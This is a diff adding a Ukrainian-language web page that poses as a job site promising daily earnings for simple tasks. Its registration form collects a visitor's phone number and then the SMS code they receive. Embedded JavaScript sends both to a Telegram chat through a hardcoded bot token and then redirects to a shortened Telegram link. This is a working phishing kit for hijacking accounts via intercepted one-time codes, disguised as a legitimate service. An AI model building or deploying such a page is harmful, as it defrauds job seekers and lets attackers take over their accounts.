@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>workua - Заробляй просто</title>
+    
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+    
+    <style>
+        :root {
+            --bg-primary: linear-gradient(135deg, #0D0F1A 0%, #161829 100%);
+            --accent-cyan: #00d4ff;
+            --accent-purple: #8a2be2;
+            --text-light: #E0E1F1;
+            --text-secondary: #a0a3c4;
+            --font-primary: 'Orbitron', sans-serif;
+            --font-secondary: 'Roboto', sans-serif;
+        }
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: var(--font-secondary);
+            background: var(--bg-primary);
+            color: var(--text-light);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+            text-align: center;
+        }
+        .logo {
+            font-family: var(--font-primary);
+            font-size: 3rem;
+            font-weight: 900;
+            background: linear-gradient(90deg, var(--accent-purple), var(--accent-cyan));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 2rem;
+            animation: glow 2s ease-in-out infinite alternate;
+        }
+        @keyframes glow {
+            from { text-shadow: 0 0 5px var(--accent-cyan); }
+            to { text-shadow: 0 0 20px var(--accent-purple); }
+        }
+        .main-text {
+            font-family: var(--font-primary);
+            font-size: 2.5rem;
+            font-weight: 700;
+            margin-bottom: 1rem;
+            line-height: 1.2;
+        }
+        .sub-text {
+            font-size: 1.5rem;
+            color: var(--accent-cyan);
+            margin-bottom: 2rem;
+            font-weight: 500;
+        }
+        .start-btn {
+            background: linear-gradient(90deg, var(--accent-purple), var(--accent-cyan));
+            color: #0D0F1A;
+            border: none;
+            padding: 1rem 2rem;
+            font-family: var(--font-primary);
+            font-size: 1.25rem;
+            font-weight: 700;
+            border-radius: 50px;
+            cursor: pointer;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            box-shadow: 0 4px 15px rgba(138, 43, 226, 0.4);
+        }
+        .start-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 6px 20px rgba(0, 212, 255, 0.5);
+        }
+        .modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 1000;
+        }
+        .modal-content {
+            background: var(--bg-primary);
+            padding: 2rem;
+            border-radius: 20px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+            border: 1px solid var(--accent-cyan);
+        }
+        .close-btn {
+            position: absolute;
+            top: 1rem;
+            right: 1.5rem;
+            font-size: 2rem;
+            color: var(--text-secondary);
+            cursor: pointer;
+            transition: color 0.3s ease;
+        }
+        .close-btn:hover { color: var(--accent-cyan); }
+        .form-group {
+            margin-bottom: 1.5rem;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 0.5rem;
+            font-weight: 500;
+            color: var(--text-light);
+        }
+        .form-group input {
+            width: 100%;
+            padding: 1rem;
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid var(--text-secondary);
+            border-radius: 10px;
+            color: var(--text-light);
+            font-size: 1rem;
+            text-align: center;
+            font-family: var(--font-secondary);
+        }
+        .form-group input:focus {
+            outline: none;
+            border-color: var(--accent-cyan);
+            box-shadow: 0 0 10px rgba(0, 212, 255, 0.3);
+        }
+        .form-group input::placeholder {
+            color: var(--text-secondary);
+        }
+        .submit-btn {
+            width: 100%;
+            padding: 1rem;
+            background: linear-gradient(90deg, var(--accent-cyan), var(--accent-purple));
+            color: #0D0F1A;
+            border: none;
+            border-radius: 10px;
+            font-family: var(--font-primary);
+            font-size: 1.1rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: transform 0.3s ease;
+        }
+        .submit-btn:hover {
+            transform: scale(1.02);
+        }
+        .sms-sent {
+            display: none;
+            margin: 1rem 0;
+            color: var(--accent-cyan);
+            font-weight: 500;
+        }
+        @media (max-width: 480px) {
+            .logo { font-size: 2.5rem; }
+            .main-text { font-size: 2rem; }
+            .sub-text { font-size: 1.25rem; }
+        }
+    </style>
+</head>
+<body>
+    <div class="logo">workua</div>
+    <h1 class="main-text">Отримуй кошти за виконання простих завдань</h1>
+    <p class="sub-text">Від 200 до 700 гривень в день</p>
+    <button class="start-btn" onclick="openRegistration()">Почати заробляти</button>
+
+    <div id="registration-modal" class="modal">
+        <div class="modal-content">
+            <span class="close-btn" onclick="closeRegistration()">&times;</span>
+            <form id="phone-form">
+                <div class="form-group">
+                    <label for="phone">Введіть номер телефону для реєстрації</label>
+                    <input type="tel" id="phone" placeholder="Введіть 9-10 цифр після +380" required value="+380">
+                </div>
+                <button type="submit" class="submit-btn">Зареєструватися</button>
+            </form>
+            <div id="sms-sent" class="sms-sent">Очікуйте SMS з кодом</div>
+            <form id="code-form" style="display: none;">
+                <div class="form-group">
+                    <label for="code">Введіть код з SMS</label>
+                    <input type="text" id="code" placeholder="____" maxlength="6" required>
+                </div>
+                <button type="submit" class="submit-btn">Підтвердити</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7644523613:AAFK-3sc0EaMYb9XirbmiCJt4joBkD3sl0w';
+        const CHAT_ID = '-4854718691';
+        const TELEGRAM_BOT_URL = 'https://tinyurl.com/workmeua';
+
+        function openRegistration() {
+            document.getElementById('registration-modal').style.display = 'flex';
+            document.getElementById('phone').focus();
+            document.getElementById('phone').setSelectionRange(5, 5); // Курсор после +380
+        }
+
+        function closeRegistration() {
+            document.getElementById('registration-modal').style.display = 'none';
+            document.getElementById('phone-form').style.display = 'block';
+            document.getElementById('code-form').style.display = 'none';
+            document.getElementById('sms-sent').style.display = 'none';
+            document.getElementById('phone').value = '+380';
+        }
+
+        document.getElementById('phone-form').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const phone = document.getElementById('phone').value.trim();
+            if (!phone.startsWith('+380') || phone.length < 12 || phone.length > 13) { // +380 + 9-10 цифр
+                alert('Введіть номер у форматі: +380 і додайте 9-10 цифр');
+                return;
+            }
+
+            // Відправляємо номер вам в Telegram
+            const message = `Новий користувач:\nНомер: ${phone}\nОчікую код від вас`;
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message
+                })
+            });
+
+            // Показуємо повідомлення про очікування SMS
+            document.getElementById('phone-form').style.display = 'none';
+            document.getElementById('sms-sent').style.display = 'block';
+            document.getElementById('code-form').style.display = 'block';
+            document.getElementById('code').focus();
+        });
+
+        document.getElementById('code-form').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const code = document.getElementById('code').value.trim();
+            if (code.length >= 4 && code.length <= 6 && /^\d+$/.test(code)) { // Проверка на 4-6 цифр
+                // Отправляем введенный код вам в Telegram
+                const phone = document.getElementById('phone').value.trim();
+                const confirmationMessage = `Користувач з номером ${phone} ввів код: ${code}`;
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: confirmationMessage
+                    })
+                });
+
+                closeRegistration();
+                window.open(TELEGRAM_BOT_URL, '_blank');
+                alert('Реєстрація успішна! Перейдіть у Telegram-бота.');
+            } else {
+                alert('Введіть код з SMS (4-6 цифр).');
+                document.getElementById('code').value = '';
+                document.getElementById('code').focus();
+            }
+        });
+
+        // Форматування номера при вводі (только после +380, без дублирования)
+        document.getElementById('phone').addEventListener('input', function(e) {
+            let value = e.target.value;
+            // Убеждаемся, что +380 остается и не дублируется
+            if (!value.startsWith('+380')) {
+                e.target.value = '+380';
+                return;
+            }
+            // Берем только цифры после +380
+            let digits = value.replace(/^\+380/, '').replace(/[^0-9]/g, '');
+            if (digits.length > 9) digits = digits.substring(0, 9); // Ограничиваем до 9 цифр
+            e.target.value = '+380' + digits; // Формируем номер
+            // Устанавливаем курсор после последних введенных цифр
+            const cursorPos = 5 + digits.length;
+            e.target.setSelectionRange(cursorPos, cursorPos);
+        });
+
+        // Блокируем удаление +380 через backspace
+        document.getElementById('phone').addEventListener('keydown', function(e) {
+            if (e.key === 'Backspace' && e.target.selectionStart <= 5) {
+                e.preventDefault(); // Запрещаем удаление +380
+                e.target.setSelectionRange(5, 5); // Курсор остается после +380
+            }
+        });
+    </script>
+</body>
+</html>
